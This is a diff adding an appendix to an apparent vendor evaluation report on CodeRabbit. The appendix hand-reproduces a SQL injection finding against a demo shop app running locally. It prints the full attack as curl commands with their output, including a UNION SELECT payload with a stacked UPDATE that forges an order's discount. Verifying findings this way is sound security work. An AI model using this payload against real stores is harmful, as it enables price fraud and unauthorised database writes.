@@ -377,5 +377,43 @@ status: failed
   <tr><td>CLI</td><td><code>coderabbit</code> 0.9.9, org coderabbit-demo; <code>coderabbit review</code> and <code>coderabbit verify</code>.</td></tr>
   <tr><td>Not available yet</td><td>Product Surface (journeys) is behind a feature flag for this org.</td></tr>
 </table>
+<h3 class="pb">Appendix C — Reproducing F1 in your own environment</h3>
+<div class="call"><b class="t">Why this matters</b> Enterprise security teams often won't accept a vendor's sandbox result on trust. CodeRabbit's reproduction guide is portable: the exact steps and payload can be re-run in the customer's own isolated environment. The run below was done manually using the instructions from the F1 finding's reproduction guide (Guide ID <code>f4e71124</code>, tested commit <code>e7a13a2</code>) — CodeRabbit's hosted "Run this guide" needs the paid Agent add-on, which is not enabled in this org.</div>
+<div class="dss">
+  <div class="head"><span class="tag f1">F1</span> The guide's commands (copied from the finding)</div>
+  <figure class="shot"><img src="shots-jpg/v2-20-repro-commands.jpg"><figcaption>The reproduction guide in the finding: three steps with copyable commands and the SQL payload.</figcaption></figure>
+  <div><span class="lbl">Setup</span>A detached checkout of <code>v2/discount-codes</code> at <code>e7a13a2</code>, <code>npm run dev</code> (gateway on <code>:8080</code>). The guide's generic <code>docker compose up --build</code> is equivalent for this app.</div>
+</div>
+<div class="dss">
+  <div class="head"><span class="tag f1">F1</span> The manual run and its result</div>
+  <div><span class="lbl">See</span>The discount request returns <b>HTTP 200</b> with <code>discountCents: 123456789</code>, and the order line echoes the injected <code>UPDATE orders SET discount_cents = ... --</code>. That value is not any seeded discount code: attacker-chosen SQL ran against the orders database, from an ordinary signed-in shopper.</div>
+  <pre class="cmd">## Waiting for gateway at http://localhost:8080 ...
+gateway up after 1s
+
+=== STEP 1: obtain a demo shopper token and create a cart order ===
+$ curl -s &quot;http://localhost:8080/api/shoppers&quot;
+[{&quot;token&quot;:&quot;demo-ada&quot;,&quot;name&quot;:&quot;Ada&quot;},{&quot;token&quot;:&quot;demo-grace&quot;,&quot;name&quot;:&quot;Grace&quot;}]
+
+SHOPPER_TOKEN=demo-ada
+$ curl -s -X POST &quot;http://localhost:8080/api/orders&quot; -H &quot;Authorization: Bearer $SHOPPER_TOKEN&quot;
+{&quot;id&quot;:&quot;ord_2RJSxknUZkvq&quot;,&quot;customerId&quot;:&quot;cus_ada0001&quot;,&quot;status&quot;:&quot;cart&quot;,&quot;lines&quot;:[],&quot;totals&quot;:{&quot;subtotalCents&quot;:0,&quot;discountCents&quot;:0,&quot;netCents&quot;:0},&quot;placedAt&quot;:null}
+
+ORDER_ID=ord_2RJSxknUZkvq
+
+=== STEP 2: apply the malicious discount code (payload from the finding) ===
+PAYLOAD=z&#x27;) UNION SELECT &#x27;INJ&#x27;,&#x27;fixed&#x27;,&#x27;0; UPDATE orders SET discount_cents = 123456789 WHERE id = &#x27;&#x27;ord_2RJSxknUZkvq&#x27;&#x27;;--&#x27;,NULL,1,NULL,NULL,0 --
+body: {&quot;code&quot;: &quot;z&#x27;) UNION SELECT &#x27;INJ&#x27;,&#x27;fixed&#x27;,&#x27;0; UPDATE orders SET discount_cents = 123456789 WHERE id = &#x27;&#x27;ord_2RJSxknUZkvq&#x27;&#x27;;--&#x27;,NULL,1,NULL,NULL,0 --&quot;}
+$ curl -s -X POST &quot;http://localhost:8080/api/orders/$ORDER_ID/discount&quot; -H auth -H content-type --data @/tmp/inj.json
+{&quot;id&quot;:&quot;ord_2RJSxknUZkvq&quot;,&quot;customerId&quot;:&quot;cus_ada0001&quot;,&quot;status&quot;:&quot;cart&quot;,&quot;lines&quot;:[{&quot;sku&quot;:&quot;DISCOUNT-INJ&quot;,&quot;name&quot;:&quot;Discount (INJ)&quot;,&quot;quantity&quot;:-1,&quot;unitPriceCents&quot;:&quot;0; UPDATE orders SET discount_cents = 123456789 WHERE id = &#x27;ord_2RJSxknUZkvq&#x27;;--&quot;,&quot;lineTotalCents&quot;:null}],&quot;totals&quot;:{&quot;subtotalCents&quot;:null,&quot;discountCents&quot;:123456789,&quot;netCents&quot;:null},&quot;placedAt&quot;:null}
+[HTTP 200]
+
+=== STEP 3: re-read the order to confirm the forged write persisted ===
+$ curl -s &quot;http://localhost:8080/api/orders/$ORDER_ID&quot;
+{&quot;id&quot;:&quot;ord_2RJSxknUZkvq&quot;,&quot;customerId&quot;:&quot;cus_ada0001&quot;,&quot;status&quot;:&quot;cart&quot;,&quot;lines&quot;:[{&quot;sku&quot;:&quot;DISCOUNT-INJ&quot;,&quot;name&quot;:&quot;Discount (INJ)&quot;,&quot;quantity&quot;:-1,&quot;unitPriceCents&quot;:&quot;0; UPDATE orders SET discount_cents = 123456789 WHERE id = &#x27;ord_2RJSxknUZkvq&#x27;;--&quot;,&quot;lineTotalCents&quot;:null}],&quot;totals&quot;:{&quot;subtotalCents&quot;:null,&quot;discountCents&quot;:123456789,&quot;netCents&quot;:null},&quot;placedAt&quot;:null}
+[HTTP 200]
+## discount_cents = 123456789 confirms attacker-chosen SQL ran against the orders DB.
+</pre>
+  <div class="call dont"><b class="t">Say it this way</b> "These are CodeRabbit's own reproduction steps, run in our environment, not its sandbox. Same payload, same result — the finding is real, and you can verify it yourself."</div>
+</div>
 </body>
 </html>
